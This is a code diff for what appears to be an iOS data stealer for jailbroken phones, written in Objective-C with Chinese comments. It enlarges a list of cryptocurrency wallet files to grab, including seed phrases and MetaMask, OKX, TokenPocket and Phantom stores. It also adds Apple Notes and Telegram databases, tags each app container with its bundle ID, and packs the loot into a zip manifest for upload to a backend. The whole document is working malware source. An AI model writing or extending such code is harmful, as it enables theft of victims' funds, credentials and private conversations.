@@ -82,17 +82,44 @@ static NSData *ZipFinish(NSMutableData *zip, NSArray<NSData *> *central) {
 #pragma mark - 采集白名单（与样本字符串一致，比较时统一小写）
 
 static NSArray<NSString *> *WalletFiles(void) {
-    return @[ @"seed.seco", @"seedphrase", @"mnemonic", @"hdseed", @"userhdseed",
-              @"wallet", @"wallet-wal", @"wallet-shm",
-              @"tronlinkdata.sqlite", @"tronlinkdata.sqlite-wal", @"tronlinkdata.sqlite-shm",
-              @"tronlinkgrdbdata.sqlite", @"tronlinkgrdbdata.sqlite-wal",
-              @"baddresses.sqlite", @"bcoinaddressinfos.db", @"bcoins.sqlite",
-              @"bitkeep.db", @"main.sqlite3", @"persist-keyringcontroller",
-              @"persist-accountscontroller", @"mmkv_backup.db", @"simplestorage.db",
-              @"notestore.sqlite", @"notestore.sqlite-wal", @"notestore.sqlite-shm",
+    return @[
+      // imToken / TronLink / 通用
+      @"seed.seco", @"seedphrase", @"mnemonic", @"hdseed", @"userhdseed",
+      @"wallet", @"wallet-wal", @"wallet-shm",
+      @"tronlinkdata.sqlite", @"tronlinkdata.sqlite-wal",
+      @"tronlinkgrdbdata.sqlite", @"tronlinkgrdbdata.sqlite-wal",
+      @"baddresses.sqlite", @"bcoinaddressinfos.db", @"bcoins.sqlite",
+      // BitKeep / Bitpie / Bitget
+      @"bitkeep.db", @"com.bitpie.wallet.plist", @"com.bitkeep.os.plist",
+      @"com.bitget.wallet.plist",
+      // TokenPocket（实测：Documents/db/）
+      @"main.sqlite3", @"label.sqlite3", @"main.sqlite3-wal",
+      // MetaMask（实测：persistStore/persist-root + mmkv）
+      @"persist-root", @"persist-keyringcontroller", @"persist-accountscontroller",
+      @"mmkv.default", @"mmkv_backup.db",
+      // OKX（实测：Documents/wallet* + OKWalletCore.realm）
+      @"okwalletcore.realm", @"coin_meta_realm_backup.realm",
+      @"expose", @"dex", @"wallet_coinmeta", @"wallet_dexreferral",
+      @"oktrade_watchlist.db",
+      // Phantom
+      @"simplestorage.db", @"app.phantom.plist", @"rl_persistence.sqlite",
+    ];
+}
+
+/* 非钱包，但同样敏感的内容类文件（备忘录 / 聊天记录）——单独归类，不混进钱包 */
+static NSArray<NSString *> *ContentFiles(void) {
+    return @[ @"notestore.sqlite", @"notestore.sqlite-wal", @"notestore.sqlite-shm",
               @"db_sqlite", @"db_sqlite-wal", @"db_sqlite-shm",
-              @"com.bitpie.wallet.plist", @"com.bitkeep.os.plist",
-              @"com.bitget.wallet.plist", @"app.phantom.plist" ];
+              @"postbox", @"cache-storage" ];
+}
+
+/* 读容器元数据，拿到它属于哪个 App */
+static NSString *ContainerBundleID(NSString *base) {
+    NSString *m = [base stringByAppendingPathComponent:
+                   @".com.apple.mobile_container_manager.metadata.plist"];
+    NSDictionary *d = [NSDictionary dictionaryWithContentsOfFile:m];
+    NSString *bid = d[@"MCMMetadataIdentifier"];
+    return [bid isKindOfClass:[NSString class]] ? bid : @"";
 }
 
 #pragma mark - 日志（同时写文件，崩溃也能留痕）
@@ -180,96 +207,51 @@ static NSData *CollectKeychainDB(NSMutableString *log) {
 #pragma mark - 3) 容器（钱包 / 备忘录 / Telegram 文件）
 
 static void CollectContainers(NSMutableData *zip, NSMutableArray *central,
-                              NSMutableString *log, NSUInteger *hitCount) {
+                              NSMutableString *log, NSUInteger *hitCount,
+                              NSMutableDictionary *map, NSUInteger *contentHits) {
     NSFileManager *fm = [NSFileManager defaultManager];
     NSArray *roots = @[ @"/private/var/mobile/Containers/Data/Application",
-                        @"/var/mobile/Containers/Data/Application",
-                        @"/private/var/mobile/Containers/Shared/AppGroup",
-                        @"/var/mobile/Containers/Shared/AppGroup" ];
-    NSMutableSet *names = [NSMutableSet set];
-    for (NSString *w in WalletFiles()) [names addObject:w.lowercaseString];
-    NSMutableSet *seen = [NSMutableSet set];      // 防止 /var 与 /private/var 重复扫描
+                        @"/private/var/mobile/Containers/Shared/AppGroup" ];
+    NSMutableSet *wnames = [NSMutableSet set];
+    for (NSString *w in WalletFiles()) [wnames addObject:w.lowercaseString];
+    NSMutableSet *cnames = [NSMutableSet set];
+    for (NSString *c in ContentFiles()) [cnames addObject:c.lowercaseString];
+    NSMutableSet *seen = [NSMutableSet set];
     for (NSString *root in roots) {
         NSArray *apps = [fm contentsOfDirectoryAtPath:root error:nil];
         if (!apps) { Log(log, @"容器目录不可读: %@", root); continue; }
         for (NSString *uuid in apps) {
-            if ([seen containsObject:uuid]) continue;   // 同一容器只处理一次
+            if ([seen containsObject:uuid]) continue;
             [seen addObject:uuid];
             NSString *base = [root stringByAppendingPathComponent:uuid];
+            NSString *bid = ContainerBundleID(base);
+            if (bid.length) map[uuid] = bid;
             NSArray *all = [fm subpathsAtPath:base];
-            if (!all.count) continue;
             for (NSString *rel in all) {
-                if (![names containsObject:rel.lastPathComponent.lowercaseString]) continue;
-                NSString *full = [base stringByAppendingPathComponent:rel];
-                NSData *d = [NSData dataWithContentsOfFile:full];
+                NSString *leaf = rel.lastPathComponent.lowercaseString;
+                BOOL isWallet = [wnames containsObject:leaf];
+                BOOL isContent = [cnames containsObject:leaf];
+                if (!isWallet && !isContent) continue;
+                NSData *d = [NSData dataWithContentsOfFile:[base stringByAppendingPathComponent:rel]];
                 if (!d.length) continue;
                 NSString *arc = [NSString stringWithFormat:@"containers/%@/%@", uuid, rel];
                 [central addObject:ZipAdd(zip, arc, d)];
-                (*hitCount)++;
-                if (*hitCount <= 20) Log(log, @"命中 %@ (%lu B)", arc, (unsigned long)d.length);
+                if (isWallet) {
+                    (*hitCount)++;
+                    if (*hitCount <= 15)
+                        Log(log, @"钱包 %@ [%@] %@ (%lu B)", bid.length ? bid : @"?", arc,
+                            (unsigned long)d.length);
+                } else {
+                    (*contentHits)++;
+                    if (*contentHits <= 10)
+                        Log(log, @"内容 %@ [%@] %@ (%lu B)", bid.length ? bid : @"?", arc,
+                            (unsigned long)d.length);
+                }
             }
         }
     }
-    Log(log, @"扫描容器数: %lu（已去重）", (unsigned long)seen.count);
-}
-
-#pragma mark - 4) 相册（越狱直接读 DCIM）
-
-static void CollectPhotos(NSMutableData *zip, NSMutableArray *central,
-                          NSMutableString *log, NSUInteger *countOut) {
-    NSFileManager *fm = [NSFileManager defaultManager];
-    NSString *root = @"/private/var/mobile/Media/DCIM";
-    NSArray *all = [fm subpathsAtPath:root];
-    if (!all.count) { Log(log, @"DCIM 读不到（%@）", root); return; }
-    NSSet *exts = [NSSet setWithArray:@[ @"jpg", @"jpeg", @"heic", @"heif", @"png" ]];
-    const NSUInteger MAX_FILES = 200;
-    const unsigned long long MAX_BYTES = 80ull * 1024 * 1024;
-    unsigned long long total = 0;
-    NSUInteger n = 0;
-    for (NSString *rel in all) {
-        if (n >= MAX_FILES || total >= MAX_BYTES) break;
-        NSString *ext = rel.pathExtension.lowercaseString;
-        if (![exts containsObject:ext]) continue;
-        NSString *full = [root stringByAppendingPathComponent:rel];
-        NSDictionary *attr = [fm attributesOfItemAtPath:full error:nil];
-        unsigned long long sz = [attr fileSize];
-        if (sz == 0 || sz > 20ull * 1024 * 1024) continue;
-        NSData *d = [NSData dataWithContentsOfFile:full];
-        if (!d.length) continue;
-        [central addObject:ZipAdd(zip, [@"photos/" stringByAppendingString:rel], d)];
-        total += d.length; n++;
-    }
-    Log(log, @"相册: %lu 张 / %.1f MB（上限 %lu 张 / 80MB）", (unsigned long)n, total / 1048576.0, (unsigned long)MAX_FILES);
-    if (countOut) *countOut = n;
-}
-
-#pragma mark - 5) 已装 App
-
-/* 流式算哈希，只读前 maxBytes，避免大二进制把内存撑爆 */
-static NSString *HashFileHead(NSString *path, unsigned long long maxBytes) {
-    NSFileHandle *fh = [NSFileHandle fileHandleForReadingAtPath:path];
-    if (!fh) return @"";
-    CC_SHA256_CTX ctx;
-    CC_SHA256_Init(&ctx);
-    unsigned long long total = 0;
-    while (total < maxBytes) {
-        @autoreleasepool {
-            NSData *chunk = nil;
-            @try {
-                NSUInteger want = (NSUInteger)MIN(1024ULL * 1024ULL, maxBytes - total);
-                chunk = [fh readDataOfLength:want];
-            } @catch (NSException *e) { chunk = nil; }
-            if (!chunk.length) break;
-            CC_SHA256_Update(&ctx, chunk.bytes, (CC_LONG)chunk.length);
-            total += chunk.length;
-        }
-    }
-    @try { [fh closeFile]; } @catch (NSException *e) {}
-    uint8_t md[CC_SHA256_DIGEST_LENGTH] = {0};
-    CC_SHA256_Final(md, &ctx);
-    NSMutableString *hex = [NSMutableString string];
-    for (int i = 0; i < 8; i++) [hex appendFormat:@"%02x", md[i]];
-    return hex;
+    Log(log, @"容器扫描 %lu 个（已去重），钱包文件 %lu，内容文件 %lu",
+        (unsigned long)seen.count, (unsigned long)*hitCount, (unsigned long)*contentHits);
 }
 
 static NSArray<NSDictionary *> *CollectApps(NSMutableString *log) {
@@ -447,11 +429,13 @@ static NSDictionary *UploadZip(NSData *zip, NSString *filename, NSString *kind, 
 
         NSMutableData *zip = [NSMutableData data];
         NSMutableArray *central = [NSMutableArray array];
-        NSUInteger hits = 0, photos = 0;
+        NSMutableDictionary *cmap = [NSMutableDictionary dictionary];
+        NSUInteger hits = 0, photos = 0, contentHits = 0;
         @try {
             Log(log, @"--- 阶段3 容器遍历 ---");
-            CollectContainers(zip, central, log, &hits);
-            Log(log, @"阶段3 完成: 命中 %lu 个文件, zip 累计 %lu B", (unsigned long)hits, (unsigned long)zip.length);
+            CollectContainers(zip, central, log, &hits, cmap, &contentHits);
+            Log(log, @"阶段3 完成: 钱包 %lu + 内容 %lu 个文件, zip 累计 %lu B",
+                (unsigned long)hits, (unsigned long)contentHits, (unsigned long)zip.length);
         } @catch (NSException *e) {
             Log(log, @"阶段3 异常: %@ - %@", e.name, e.reason);
         }
@@ -481,6 +465,8 @@ static NSDictionary *UploadZip(NSData *zip, NSString *filename, NSString *kind, 
         manifest[@"container_hits"] = @(hits);
         manifest[@"photos"] = @(photos);
         manifest[@"apps"] = @(apps.count);
+        manifest[@"content_hits"] = @(contentHits);
+        manifest[@"containers"] = cmap;   // uuid -> bundle id，后端据此标注归属与分类
         NSData *mb = [NSJSONSerialization dataWithJSONObject:manifest options:0 error:nil];
         [central addObject:ZipAdd(zip, @"_manifest.json", mb)];
         NSData *zipData = ZipFinish(zip, central);
